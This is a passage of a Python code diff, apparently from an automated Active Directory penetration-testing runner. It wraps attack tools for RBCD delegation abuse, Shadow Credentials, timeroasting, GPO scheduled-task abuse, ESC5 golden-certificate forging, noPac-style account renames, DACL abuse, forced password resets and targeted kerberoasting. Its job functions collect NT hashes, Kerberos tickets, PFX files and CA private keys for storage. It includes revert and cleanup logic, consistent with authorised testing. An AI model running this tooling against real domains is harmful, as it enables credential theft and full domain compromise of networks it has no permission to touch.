+                    result["change"] = delegation.rbcd_change_record(req)
+                    result["change"]["reverted"] = False
+                    result["left_open"] = True
+                else:
+                    rbcd_wrote = True
+                    await _delegation_rbcd_revert(job, req, result, workdir)
+                    rbcd_wrote = False
+                    result["change"] = delegation.rbcd_change_record(req)
+                    result["change"]["reverted"] = bool(result.get("reverted"))
+            elif op == delegation.Operation.rbcd_remove:
+                out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
+                if out is None:
+                    return
+                r = delegation.parse_rbcd_revert(out)
+                result.update(removed=r["reverted"], error=r["error"],
+                              delegate_from=req.delegate_from, delegate_to=req.delegate_to)
+                if not r["reverted"]:
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or (r.get("error") or "rbcd remove did not apply"))
+                    return
+            else:  # getST: constrained / s4u2self -> a ticket
+                out = await _exec(job, [script, *delegation.build_argv(req)], workdir=workdir)
+                if out is None:
+                    return
+                g = delegation.parse_getst(out)
+                result.update(success=g["success"], impersonated=g["impersonated"], error=g["error"])
+                if op is delegation.Operation.request:
+                    # nothing is impersonated: say for which service the ticket is
+                    result["spn"] = req.spn or ""
+                if g["success"] and g["ccache_path"]:
+                    cc = next((p for p in sorted(workdir.rglob("*.ccache"))
+                               if p.name == Path(g["ccache_path"]).name), None)
+                    if cc and cc.is_file():
+                        result["ccache_b64"] = base64.b64encode(cc.read_bytes()).decode("ascii")
+                        result["ccache_name"] = cc.name
+            job["delegation"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", delegation={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", delegation={}, stderr=job.get("stderr") or f"delegation failed: {exc}")
+        finally:
+            if rbcd_wrote:  # write applied but revert never ran: close it now, record the manual command
+                try:
+                    await _delegation_rbcd_revert(job, req, result, workdir)
+                except Exception:
+                    result["revert_failed"] = True
+                if result.get("revert_failed"):
+                    result.setdefault("manual_revert",
+                                      " ".join([script, *delegation.build_rbcd_revert_argv(req, mask=True)]))
+                    job["delegation"] = result
+            procs.pop(job["id"], None)
+            _shred(workdir)  # the getST ccache is clear on disk
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def _delegation_rbcd_revert(job: dict, req: delegation.DelegationRequest, result: dict,
+                                      workdir: Path) -> None:
+        """Remove exactly our delegate_from SID from the victim's RBCD attribute. A failed revert is
+        LOUD: revert_failed + the exact masked manual command, reverted left False."""
+        out = await _exec(job, [delegation.BINARY[req.operation], *delegation.build_rbcd_revert_argv(req)],
+                          workdir=workdir)
+        if out is None:
+            result["revert_failed"] = True
+            result["manual_revert"] = " ".join([delegation.BINARY[req.operation],
+                                                 *delegation.build_rbcd_revert_argv(req, mask=True)])
+            return
+        r = delegation.parse_rbcd_revert(out)
+        result["reverted"] = r["reverted"]
+        if not r["reverted"]:
+            result["revert_failed"] = True
+            result["manual_revert"] = " ".join([delegation.BINARY[req.operation],
+                                                 *delegation.build_rbcd_revert_argv(req, mask=True)])
+
+    async def run_shadowcred(job: dict, workdir: Path, req: shadowcred.ShadowCredRequest, lock: dict) -> None:
+        """Standalone Shadow Credentials: nxc adds a KeyCredentialLink on the target, certipy auth turns
+        the PFX into the target's NT hash + a TGT (UnPAC-the-hash), then nxc removes exactly the key we
+        added. AD WRITE, reverted in this one job. The PFX and the TGT ccache are clear on disk, so the
+        workdir is tmpfs-preferring and SHREDDED; the PFX (base64) and NT hash ride the job back for the
+        depot. A failed revert is LOUD (revert_failed + the exact DeviceID-keyed manual command)."""
+        result: dict = {"added": False, "device_id": None, "target": None, "minted": False,
+                        "authenticated": False, "pfx_b64": None, "pfx_name": None, "nt_hash": None,
+                        "lm_hash": None, "upn": None, "reverted": False, "revert_failed": False,
+                        "revert_detail": "", "manual_revert": None, "change": {}}
+        device_id = None
+        added = False
+        try:
+            add_out = await _exec(job, shadowcred.build_add_argv(req), workdir=workdir)
+            if add_out is None:
+                return
+            a = shadowcred.parse_add(add_out)
+            if not a["ok"] or not a.get("device_id"):
+                if job["status"] != "cancelled":
+                    job.update(status="failed", stderr=job.get("stderr") or "the shadow credential was not added")
+                return
+            device_id = a["device_id"]
+            added = True
+            result.update(added=True, device_id=device_id, target=a.get("target"))
+            pfxs = sorted(workdir.rglob("*.pfx"))
+            declared = a.get("pfx_path")
+            pfx_file = next((p for p in pfxs if declared and p.name == Path(declared).name),
+                            pfxs[-1] if pfxs else None)
+            if pfx_file and pfx_file.is_file():
+                result.update(pfx_b64=base64.b64encode(pfx_file.read_bytes()).decode("ascii"),
+                              pfx_name=pfx_file.name, minted=True)
+                if req.authenticate:
+                    auth_out = await _exec(job, shadowcred.build_auth_argv(req, pfx_path=str(pfx_file)),
+                                           workdir=workdir)
+                    if auth_out is not None:
+                        au = shadowcred.parse_auth(auth_out)
+                        result.update(nt_hash=au["nt_hash"], lm_hash=au["lm_hash"], upn=au["upn"],
+                                      authenticated=bool(au["nt_hash"]))
+            await _shadowcred_teardown(job, req, result, device_id, workdir)
+            added = False
+            result["change"] = shadowcred.change_record(req, device_id=device_id,
+                                                        reverted=bool(result.get("reverted")))
+            job["shadowcred"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", shadowcred={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", shadowcred={}, stderr=job.get("stderr") or f"shadow credentials failed: {exc}")
+        finally:
+            if added and device_id:  # added but revert never ran: close it now
+                try:
+                    await _shadowcred_teardown(job, req, result, device_id, workdir)
+                except Exception:
+                    result["revert_failed"] = True
+                if result.get("revert_failed"):
+                    result.setdefault("manual_revert",
+                                      shadowcred.manual_revert_command(req, device_id=device_id))
+                    job["shadowcred"] = result
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def _shadowcred_teardown(job: dict, req: shadowcred.ShadowCredRequest, result: dict,
+                                   device_id: str, workdir: Path) -> None:
+        """Remove exactly the KeyCredential DeviceID we added. Loud on failure."""
+        out = await _exec(job, shadowcred.build_remove_argv(req, device_id=device_id), workdir=workdir)
+        if out is None:
+            result["revert_failed"] = True
+            result["manual_revert"] = shadowcred.manual_revert_command(req, device_id=device_id)
+            return
+        r = shadowcred.parse_remove(out)
+        result["reverted"], result["revert_detail"] = r["ok"], "key credential removed" if r["ok"] else ""
+        if not r["ok"]:
+            result["revert_failed"] = True
+            result["manual_revert"] = shadowcred.manual_revert_command(req, device_id=device_id)
+
+    async def run_nxc_reads(job: dict, workdir: Path, req: nxc_reads.NxcReadRequest, lock: dict) -> None:
+        """One read-only NetExec module (pre2k over LDAP, webdav or timeroast over SMB). What it
+        recovers -- a pre-created computer account's confirmed password, the tickets pre2k saves
+        under its state directory (the job's workspace), the SNTP-MS hashes of timeroast -- are
+        SECRETS: parsed in memory here for the core to put in the depot, and written nowhere else by
+        the runner. The workspace is shredded when the job ends."""
+        try:
+            out = await _exec_nxc(job, nxc_reads.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            parsed = nxc_reads.parse_nxc_read(req.module, out)
+            if req.module is nxc_reads.ReadModule.pre2k:
+                parsed["secrets"].extend(nxc_reads.collect_pre2k_tickets(workdir))
+            if job["status"] != "cancelled" and (why := parsed.get("metadata", {}).get("error")):
+                # the module's own failure bullet: it could not ask, and said so (exiting 0)
+                job.update(status="failed", stderr=job.get("stderr") or str(why))
+                return
+            if job["status"] != "cancelled" and req.module is nxc_reads.ReadModule.reach \
+                    and parsed.get("metadata", {}).get("reachable") is None:
+                job.update(status="failed", stderr=job.get("stderr") or "the host said neither that it could "
+                           "reach the address nor that it could not")
+                return
+            job["nxc_reads"] = parsed
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", nxc_reads={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", nxc_reads={}, stderr=job.get("stderr") or f"nxc reads failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_gettgt(job: dict, workdir: Path, req: gettgt.GetTgtRequest, lock: dict) -> None:
+        """Ask for a ticket-granting ticket with getTGT.py. The tool writes the credential cache into
+        the job's workspace; it is KEY MATERIAL, read here in memory for the core to put in the depot,
+        and the workspace is shredded when the job ends. The run is judged by whether a cache was
+        written, not by the exit code: the tool exits 0 on a refusal too."""
+        try:
+            out = await _exec(job, [gettgt.BINARY, *gettgt.build_argv(req)], workdir=workdir)
+            if out is None:
+                return
+            got = gettgt.parse_gettgt(out)
+            result: dict = {"saved": got["saved"], "ccache_name": got["ccache_name"], "error": got["error"]}
+            cc = next(iter(sorted(workdir.glob("*.ccache"))), None)
+            if got["saved"] and cc is not None and cc.is_file():
+                result["ccache_b64"] = base64.b64encode(cc.read_bytes()).decode("ascii")
+                result["ccache_name"] = cc.name
+            else:
+                result["saved"] = False
+                if job["status"] != "cancelled":
+                    job.update(status="failed", stderr=job.get("stderr") or got["error"]
+                               or "no ticket was saved")
+                return
+            job["gettgt"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", gettgt={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", gettgt={}, stderr=job.get("stderr") or f"ticket request failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_cert_auth(job: dict, workdir: Path, req: certlogin.CertLoginRequest,
+                             lock: dict) -> None:
+        """Authenticate with a certificate. The certificate is written into the job's workspace as a
+        file (certipy takes a path), the workspace is shredded when the job ends, and what the run
+        recovers -- the NT hash and the ticket-granting ticket -- rides the job back for the depot,
+        written nowhere else on disk. certipy exits 0 on a refusal too, so the run is judged by what
+        it recovered, not by the exit code."""
+        result: dict = {"nt_hash": None, "lm_hash": None, "upn": None}
+        try:
+            try:
+                pfx = base64.b64decode(req.certificate_b64, validate=True)
+            except (ValueError, TypeError) as exc:
+                job.update(status="failed", stderr="the certificate is not valid base64")
+                raise ValueError("not base64") from exc
+            pfx_path = workdir / certlogin.PFX_NAME
+            pfx_path.write_bytes(pfx)
+            out = await _exec(job, certlogin.build_argv(req, pfx_path=str(pfx_path)), workdir=workdir)
+            if out is None:
+                return
+            got = certipy.parse_auth_outcome(out)
+            result.update(nt_hash=got["nt_hash"], lm_hash=got["lm_hash"], upn=got["upn"])
+            if got["nt_hash"] and got["ccache_path"]:
+                cc = next((p for p in sorted(workdir.rglob("*.ccache"))
+                           if p.name == Path(got["ccache_path"]).name), None)
+                if cc and cc.is_file():
+                    result["ccache_b64"] = base64.b64encode(cc.read_bytes()).decode("ascii")
+                    result["ccache_name"] = cc.name
+            if not got["nt_hash"]:
+                lines = [line.strip() for line in out.splitlines() if line.strip()]
+                result["error"] = next((line for line in reversed(lines)
+                                        if "error" in line.lower() or "fail" in line.lower()), "")
+                if job["status"] != "cancelled":
+                    job.update(status="failed", stderr=job.get("stderr") or result["error"]
+                               or "the certificate did not authenticate: no hash came back")
+                return
+            job["cert_auth"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", cert_auth={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", cert_auth={}, stderr=job.get("stderr") or f"certificate login failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_mssql(job: dict, workdir: Path, req: mssql.MssqlRequest, lock: dict) -> None:
+        """One NetExec mssql run: a read, a write on the server, or one command. The parsed result
+        rides the job back (a command's output is the target's text, for the plan's artifact); no
+        secret is recovered and nothing is written to disk here."""
+        try:
+            out = await _exec_nxc(job, mssql.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            result = mssql.parse_mssql(req, out)
+            job["mssql"] = result
+            failed = result.get("error")
+            if failed and job["status"] != "cancelled":
+                # a refused login, a role that could not be granted, a command that did not run
+                job.update(status="failed", mssql={}, stderr=job.get("stderr") or str(failed))
+                return
+            job["mssql"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", mssql={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", mssql={}, stderr=job.get("stderr") or f"mssql failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_coerce(job: dict, workdir: Path, req: relay.CoerceRequest, lock: dict) -> None:
+        """One NetExec coerce_plus run, through _exec_nxc so a host that does not answer is a failure
+        and not a coercion that "found nothing". The result is metadata only."""
+        try:
+            out = await _exec_nxc(job, relay.build_coerce_argv(req), workdir=workdir)
+            if out is None:
+                return
+            job["coerce"] = {"sent": True, **relay.parse_coerce(out)}
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", coerce={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", coerce={}, stderr=job.get("stderr") or f"coercion failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_dns_records(job: dict, workdir: Path, req: dnsrecords.DnsRecordsRequest,
+                              lock: dict) -> None:
+        """One adidnsdump run: the domain's DNS records read over LDAP, written by the tool to a file
+        in the workspace. The file is the result (names and addresses, the directory's own text);
+        no file means the tool could not ask, and what it printed is the error."""
+        result: dict = {}
+        try:
+            outfile = workdir / dnsrecords.OUTFILE
+            out = await _exec(job, dnsrecords.build_dns_argv(req, outfile=str(outfile)), workdir=workdir)
+            if out is None:
+                return
+            text = outfile.read_text(encoding="utf-8", errors="replace") if outfile.is_file() else ""
+            result = dnsrecords.parse_dns_records(text, shown_error=out if not text else "")
+            if result["error"] and job["status"] != "cancelled":
+                job.update(status="failed", dns_records={}, stderr=job.get("stderr") or result["error"])
+                return
+            job["dns_records"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", dns_records={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", dns_records={}, stderr=job.get("stderr") or f"dns_records failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_gpo_abuse(job: dict, workdir: Path, req: gpoabuse.GpoAbuseRequest,
+                            lock: dict) -> None:
+        """One pygpoabuse run: a scheduled task written into a GPO, or its removal. The write is NOT
+        reverted here: the change record says it is left in place, with the masked command that
+        removes it. The tool exits 0 on some failures, so its own success line is what counts."""
+        result: dict = {"operation": req.operation.value}
+        try:
+            out = await _exec(job, gpoabuse.build_gpo_argv(req), workdir=workdir)
+            if out is None:
+                return
+            result = gpoabuse.parse_gpo(req, out)
+            failed = result.get("error")
+            if failed and job["status"] != "cancelled":
+                job.update(status="failed", gpo_abuse={}, stderr=job.get("stderr") or str(failed))
+                return
+            if req.operation is gpoabuse.GpoOperation.add:
+                result["manual_revert"] = gpoabuse.cleanup_command(req)
+                result["change"] = gpoabuse.gpo_change_record(req, str(result.get("task") or ""))
+                result["left_open"] = True
+            job["gpo_abuse"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", gpo_abuse={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", gpo_abuse={}, stderr=job.get("stderr") or f"gpo_abuse failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_esc5(job: dict, workdir: Path, req: esc5.Esc5Request, lock: dict) -> None:
+        """ESC5, the golden certificate, as one job: `certipy ca -backup` takes the CA's certificate
+        and private key off its host (a service the tool creates there, starts and deletes);
+        `certipy req` takes a certificate of the login's own to forge from; `certipy forge` writes
+        a certificate for the account named. Both certificates are KEY MATERIAL: they leave inside
+        the job result for the core to put in the depot, and the workspace that held them is
+        shredded. The change record says what the backup did on the host."""
+        result: dict = {"ca": req.ca, "upn": req.upn, "backed_up": False, "forged": False,
+                        "cleaned_up": False}
+
+        async def failed(why: str) -> None:
+            if job["status"] != "cancelled":
+                job.update(status="failed", esc5={}, stderr=job.get("stderr") or why)
+
+        try:
+            out = await _exec(job, esc5.build_backup_argv(req), workdir=workdir)
+            if out is None:
+                return
+            b = esc5.parse_backup(out)
+            result["cleaned_up"] = b["cleaned_up"]
+            result["change"] = esc5.host_change_record(req, b["cleaned_up"])
+            key = esc5.file_inside(workdir, b["key_path"]) if b["backed_up"] else None
+            if key is None:
+                await failed(b["error"] or "the backup's file was not where the tool said it wrote it")
+                return
+            result["backed_up"] = True
+            result["ca_key_b64"] = esc5.file_b64(key)
+            template: str | None = None
+            if req.template:
+                t_out = await _exec(job, esc5.build_template_argv(req), workdir=workdir)
+                if t_out is None:
+                    return
+                t = esc5.parse_template_request(t_out)
+                taken = esc5.file_inside(workdir, t["template_path"]) if t["issued"] else None
+                if taken is None:
+                    await failed(t["error"] or "the template certificate was not where the tool said it wrote it")
+                    return
+                template = str(taken)
+                result["template"] = req.template
+            f_out = await _exec(job, esc5.build_forge_argv(str(key), req, template_path=template),
+                                workdir=workdir)
+            if f_out is None:
+                return
+            f = esc5.parse_forge(f_out)
+            forged = esc5.file_inside(workdir, f["forged_path"]) if f["forged"] else None
+            if forged is None:
+                await failed(f["error"] or "the forged certificate was not where the tool said it wrote it")
+                return
+            result.update(forged=True, forged_b64=esc5.file_b64(forged))
+            job["esc5"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", esc5={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", esc5={}, stderr=job.get("stderr") or f"esc5 failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_ad_account(job: dict, workdir: Path, req: adaccount.AccountRequest,
+                             lock: dict) -> None:
+        """One `certipy account` run: a read of an account's naming attributes, the creation of a
+        computer account, or a change to an account's SPNs, DNS name or sAMAccountName. An update
+        reads the account first, in the same job, so the change can be put back. On a create the
+        new account's password is made HERE, passed to the tool, and comes back inside the job for
+        the core to put in the depot: KEY MATERIAL, written nowhere on disk. The writes are not
+        reverted here: the change record says so and carries the masked command that undoes them."""
+        result: dict = {"action": req.action.value}
+        try:
+            before: dict = {}
+            if req.action is adaccount.Action.update:
+                read = req.model_copy(update={"action": adaccount.Action.read, "dns": None,
+                                              "spns": None, "sam": None})
+                read_out = await _exec(job, adaccount.build_argv(read), workdir=workdir)
+                if read_out is None:
+                    return
+                held = adaccount.parse_read(read_out)
+                if not held.get("found"):
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", ad_account={}, stderr=job.get("stderr") or (
+                            held.get("error") or f"the account {req.user} could not be read, so it was not changed"))
+                    return
+                before = adaccount._before_of(held)
+            if req.action is adaccount.Action.create:
+                req = req.model_copy(update={"computer_password": secrets.token_urlsafe(24)})
+            out = await _exec(job, adaccount.build_argv(req), workdir=workdir)
+            if out is None:
+                return
+            result = adaccount.parse_account(req, out)
+            failed = result.get("error")
+            if failed and job["status"] != "cancelled":
+                # a refused login, a quota used up, a name that exists, an account not found
+                job.update(status="failed", ad_account={}, stderr=job.get("stderr") or str(failed))
+                return
+            account = result.get("account") or req.user
+            if req.action is adaccount.Action.update:
+                result["before"] = before
+                result["renamed_to"] = req.sam or ""      # a name without the $ is the noPac state
+                result["manual_revert"] = adaccount.revert_command(req, before)
+            if req.action is adaccount.Action.create and result.get("created"):
+                result["manual_revert"] = addcomputer.manual_delete_command(
+                    req.domain, req.username, req.dc_ip, account)
+            if req.action is not adaccount.Action.read:
+                changed = sorted(result.get("cleared") or []) + sorted(result.get("set") or []) \
+                    if req.action is adaccount.Action.update else ["sAMAccountName", "dNSHostName",
+                                                                   "servicePrincipalName"]
+                result["change"] = {
+                    "kind": "account_attributes" if req.action is adaccount.Action.update
+                    else "computer_account",
+                    "object": account, "value": ", ".join(changed),
+                    "revert_hint": result.get("manual_revert"), "reverted": False}
+                result["left_open"] = True
+            job["ad_account"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", ad_account={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", ad_account={}, stderr=job.get("stderr") or f"ad_account failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_addcomputer(job: dict, workdir: Path, req: addcomputer.AddComputerRequest,
+                              lock: dict) -> None:
+        """Create or delete a machine account with addcomputer.py. One exec, one directory write that
+        is NOT reverted here: the account is meant to stay (add) or is gone (delete). On success of an
+        add the job carries the new account's password, generated by the tool and printed by it; it is
+        KEY MATERIAL, read here in memory for the core to put in the depot, and written nowhere on
+        disk. The change record says the write is left in place, with the masked command that undoes it."""
+        result: dict = {"operation": req.operation.value}
+        try:
+            out = await _exec(job, [addcomputer.BINARY, *addcomputer.build_argv(req)], workdir=workdir)
+            if out is None:
+                return
+            if req.operation is addcomputer.Operation.delete:
+                r = addcomputer.parse_delete(out)
+                result.update(removed=r["removed"], computer=r["computer"], error=r["error"])
+                if not r["removed"]:
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or (r["error"] or "the account was not deleted"))
+                    return
+                result["change"] = addcomputer.change_record(req, r["computer"] or "")
+                result["change"]["reverted"] = True
+            else:
+                r = addcomputer.parse_add(out)
+                result.update(added=r["added"], computer=r["computer"], error=r["error"])
+                if r["added"] and r["computer_password"]:
+                    result["computer_password"] = r["computer_password"]
+                    result["change"] = addcomputer.change_record(req, r["computer"] or "")
+                    result["change"]["reverted"] = False
+                    result["left_open"] = True
+                else:
+                    if job["status"] != "cancelled":
+                        job.update(status="failed", stderr=job.get("stderr") or (r["error"] or "the account was not created"))
+                    return
+            job["addcomputer"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", addcomputer={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", addcomputer={}, stderr=job.get("stderr") or f"addcomputer failed: {exc}")
+        finally:
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def run_dacl(job: dict, workdir: Path, req: dacl.DaclRequest, lock: dict) -> None:
+        """DACL/ACL abuse. Each operation is an AD WRITE paired with its exact inverse, reverted in
+        this one job: grant_rights (remove the ACE), grant_ownership (restore the prior owner, read
+        first), add_group_member (remove the member), force_change_password (restore the prior hash
+        IFF known -- otherwise the reset is not reversible and that is said plainly, never faked),
+        targeted_kerberoast (self-reverting: it writes a temp SPN, roasts, removes the SPN internally).
+        A failed revert is LOUD. The roast hashes are secrets that ride the job back for the depot."""
+        setup_parse = {
+            dacl.DaclOperation.grant_rights: dacl.parse_dacl_modify,
+            dacl.DaclOperation.grant_ownership: dacl.parse_owner_modify,
+            dacl.DaclOperation.force_change_password: dacl.parse_changepw,
+            dacl.DaclOperation.add_group_member: dacl.parse_modify_group,
+            dacl.DaclOperation.remove_rights: dacl.parse_dacl_modify,
+            dacl.DaclOperation.restore_ownership: dacl.parse_owner_modify,
+            dacl.DaclOperation.remove_group_member: dacl.parse_modify_group,
+        }
+        result: dict = {"operation": req.operation.value, "setup_ok": False, "reverted": False,
+                        "revert_failed": False, "revert_detail": "", "manual_revert": None,
+                        "self_reverting": req.is_self_reverting(), "hashes": [], "change": {}}
+        original_owner_sid = None
+        setup_done = False
+        try:
+            if req.operation is dacl.DaclOperation.grant_ownership:
+                read_out = await _exec(job, dacl.build_owner_read_argv(req), workdir=workdir)
+                if read_out is None:
+                    return
+                original_owner_sid = dacl.parse_owner_read(read_out).get("owner_sid")
+                if not original_owner_sid:
+                    # Nothing has been written yet. The write is what cannot be undone without this
+                    # SID, so it does not happen: the old code wrote first and found out in the revert.
+                    if job["status"] != "cancelled":
+                        job.update(status="failed",
+                                   stderr=job.get("stderr") or f"the current owner of {req.target} could not be read; nothing was written")
+                    return
+            setup_out = await _exec(job, dacl.build_setup_argv(req), workdir=workdir)
+            if setup_out is None:
+                return
+            if req.is_self_reverting():
+                kr = dacl.parse_targeted_kerberoast(setup_out)
+                result["setup_ok"] = kr["ok"]
+                result["hashes"] = kr.get("hashes", [])
+                if kr["spn_left"]:
+                    # The tickets were roasted and a change is still on these accounts. Loot and a
+                    # loud warning, like the other tools: never a clean "done" over an open window.
+                    result["revert_failed"] = True
+                    result["revert_detail"] = "temporary SPN not removed: " + ", ".join(kr["spn_left"])
+                    result["manual_revert"] = " ".join(dacl.spn_left_hint(user) for user in kr["spn_left"])
+                elif not kr["ok"]:
+                    result["error"] = kr["error"]
+            else:
+                result["setup_ok"] = setup_parse[req.operation](setup_out)["ok"]
+                if not result["setup_ok"]:
+                    # the tool's own words for why (it prints them and exits 0), not only "did not apply"
+                    result["error"] = _tool_failure(setup_out)
+            if not result["setup_ok"]:
+                if job["status"] != "cancelled":
+                    job.update(status="failed", stderr=job.get("stderr") or result.get("error")
+                               or "the DACL write did not apply")
+                return
+            if req.is_inverse():   # the write came off: this run was the revert
+                result["reverted"] = True
+                setup_done = False
+            elif req.is_left_open():   # kept on purpose: a later plan uses what it gave
+                result["left_open"] = True
+                if original_owner_sid:
+                    result["original_owner"] = original_owner_sid   # what restore_ownership needs
+                setup_done = False
+            else:
+                setup_done = not req.is_self_reverting()
+            if setup_done:
+                await _dacl_teardown(job, req, result, original_owner_sid, setup_parse, workdir)
+                setup_done = False
+            result["change"] = dacl.change_descriptor(req, original_owner_sid=original_owner_sid)
+            # A self-reverting operation counts as reverted only if nothing is left behind.
+            result["change"]["reverted"] = (bool(result.get("reverted")) if not req.is_self_reverting()
+                                            else not result.get("revert_failed"))
+            if result["change"]["reverted"] is False:   # a kept write: the command that closes it, masked
+                result["manual_revert"] = dacl.manual_revert_command(req, original_owner_sid=original_owner_sid)
+            job["dacl"] = result
+            if job["status"] != "cancelled":
+                job["status"] = "done"
+            after = await gate()
+            if job["status"] == "done" and (broke := _egress_broke(lock, after)):
+                job.update(status="failed", dacl={}, stderr=broke + "Result discarded; run it again.")
+        except Exception as exc:
+            job.update(status="failed", dacl={}, stderr=job.get("stderr") or f"dacl abuse failed: {exc}")
+        finally:
+            if setup_done:  # write applied but revert never ran: close it now
+                try:
+                    await _dacl_teardown(job, req, result, original_owner_sid, setup_parse, workdir)
+                except Exception:
+                    result["revert_failed"] = True
+                if result.get("revert_failed"):
+                    result.setdefault("manual_revert",
+                                      dacl.manual_revert_command(req, original_owner_sid=original_owner_sid))
+                    job["dacl"] = result
+            procs.pop(job["id"], None)
+            _shred(workdir)
+            job["finished"] = datetime.now(timezone.utc).isoformat(timespec="seconds")
+
+    async def _dacl_teardown(job: dict, req: dacl.DaclRequest, result: dict,
+                             original_owner_sid: str | None, setup_parse: dict, workdir: Path) -> None:
+        """Run the operation's inverse. build_revert_argv returns None when no deterministic revert
+        exists (a password reset with no prior hash): then the change is recorded as not reversible,
+        honestly, never flagged reverted. Any other failure is LOUD (revert_failed + manual command)."""
+        argv = dacl.build_revert_argv(req, original_owner_sid=original_owner_sid)
+        if argv is None:
+            result["reverted"] = False
+            if req.operation is dacl.DaclOperation.force_change_password:
+                result["revert_detail"] = "password reset cannot be undone without the prior hash"
+            return
+        out = await _exec(job, argv, workdir=workdir)
+        if out is None:
+            result["revert_failed"] = True
+            result["manual_revert"] = dacl.manual_revert_command(req, original_owner_sid=original_owner_sid)
+            return
+        ok = setup_parse[req.operation](out)["ok"]
+        result["reverted"], result["revert_detail"] = ok, "revert applied" if ok else ""
+        if not ok:
+            result["revert_failed"] = True
+            result["manual_revert"] = dacl.manual_revert_command(req, original_owner_sid=original_owner_sid)
+
+    def _workspace(sid: str, *, memory: bool = False) -> Path:
+        """The one directory a job owns: its tools run in it, and their HOME, TMPDIR and nxc state
+        live inside it (tool_env). It is shredded when the job ends, however it ends (_supervise).
+
+        `memory` prefers a tmpfs mount (/dev/shm) for jobs whose loot is small and secret -- a minted
+        PFX, a forged ticket -- so it never touches disk. The tmpfs is small (64 MB by default) and
+        a dump runs to hundreds of MB, so everything else stays on disk, where _shred overwrites
+        before it removes. tmpfs absent or full means the disk, never an error."""
+        prefix = f"th-{sid}-"
+        if memory and os.path.isdir("/dev/shm") and os.access("/dev/shm", os.W_OK):
